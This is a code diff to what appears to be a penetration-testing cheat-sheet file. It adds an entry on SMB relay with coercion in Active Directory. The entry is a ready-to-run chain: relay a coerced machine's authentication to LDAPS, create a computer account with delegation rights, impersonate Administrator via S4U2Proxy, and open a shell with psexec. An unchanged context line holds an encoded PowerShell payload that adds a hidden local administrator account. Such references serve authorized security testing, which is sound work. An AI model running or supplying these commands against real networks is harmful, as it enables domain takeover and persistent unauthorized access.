@@ -86,6 +86,50 @@ sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server # this will dum
 sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell -enc bgBlAHQAIAB1AHMAZQByACAAIgB0AGUAbQBwAFUAcwBlAHIARwAiACAAIgBEAGkAZgBmAFAAdwBvAHIAZAA5ADUAMQAiACAALwBhAGQAZAAgADsAIABuAGUAdAAgAGwAbwBjAGEAbABnAHIAbwB1AHAAIABBAGQAbQBpAG4AaQBzAHQAcgBhAHQAbwByAHMAIAAiAHQAZQBtAHAAVQBzAGUAcgBHACIAIAAvAGEAZABkACAAOwAgAHIAZQBnACAAYQBkAGQAIAAiAEgASwBMAE0AXABTAE8ARgBUAFcAQQBSAEUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABQAG8AbABpAGMAaQBlAHMAXABTAHkAcwB0AGUAbQAiACAALwB2ACAATABvAGMAYQBsAEEAYwBjAG8AdQBuAHQAVABvAGsAZQBuAEYAaQBsAHQAZQByAFAAbwBsAGkAYwB5ACAALwB0ACAAUgBFAEcAXwBEAFcATwBSAEQAIAAvAGQAIAAxACAALwBmAA=="
 
 ##### END EXPLOITATION`
+            },
+            {
+                title: "ntlmrelayx - smb relay (with coerce/ coercion)",
+                explanation: "Use 'ntlmrelayx' with nxc coerce_plus module to perform SMB relay attacks in an Active Directory environment.",
+                language: bash,
+                command: "ntlmrelayx - smb relay # (with coerce/ coercion)",
+                command_variation: `##### DESCRIPTION
+# In order to perform an SMB relay attack with coercion, you can use ntlmrelayx with the coerce_plus module of nxc. This will allow you to coerce a target machine to authenticate to you, which will then add a computer account to the domain, add delegation rights to that account and allow it to impersonate users on the target system via S4U2Proxy.
+
+##### REQUIREMENTS:
+# - LDAP signing and channel binding must be disabled/not enforced on the DC
+# - Machine Account Quota (MAQ) > 0 to create a new computer account (default: 10)
+# - LDAPS must be available on the DC (computer account creation requires encryption)
+# - You can only configure RBCD on the machine whose authentication you relay (SELF write access)
+# - The user to impersonate must not be in Protected Users or have the "sensitive and cannot be delegated" flag
+
+##### REFERENCE:
+# https://labs.jumpsec.com/ntlm-relaying-making-the-old-new-again/ - # LDAP Signing - RBCD
+
+##### START EXPLOITATION
+# 1. Check if ldap signing is disabled on the target (DC) and if MAQ > 0
+nxc ldap {{DOMAIN}}.{{ROOTDNS}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M maq
+
+# 2. setup impacket-ntlmrelayx
+impacket-ntlmrelayx -t ldaps://{{DOMAIN}}.{{ROOTDNS}} --delegate-access --remove-mic -smb2support
+
+# 3. Coerce target machine to authenticate to us (separate terminal), this will add a computer account to the domain, add delegation rights to that account and allow it to impersonate users on the target system via S4U2Proxy
+nxc smb {{TARGET_HOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -M coerce_plus -o LISTENER={{LHOST}}
+
+# Expected output from ntlmrelayx:
+# [*] (SMB): Authenticating against ldaps://{{DOMAIN}}.{{ROOTDNS}} SUCCEED
+# [*] Adding new computer with username: XXXXXXXX$ and password: YYYYYYYY result: OK
+# [*] Delegation rights modified succesfully!
+# [*] XXXXXXXX$ can now impersonate users on {{TARGET_NAME}}$ via S4U2Proxy
+
+# 4. Note the created computer account and password from output, then request A service ticket
+impacket-getST -spn 'cifs/{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "Administrator" '{{DOMAIN}}'/'{{NEW_COMPUTER}}$':'{{NEW_PASSWORD}}' -dc-ip {{RHOST}}
+
+# once the kerberos ticket is retrieved, you can impersonate the administrator user on the target system (for example:)
+export KRB5CCNAME=Administrator@{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}@{{DOMAIN}}.{{ROOTDNS}}.ccache
+nxc smb {{target_hostname}} --use-kcache
+psexec.py -k {{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}
+
+##### END EXPLOITATION`
             }
         ]
     },
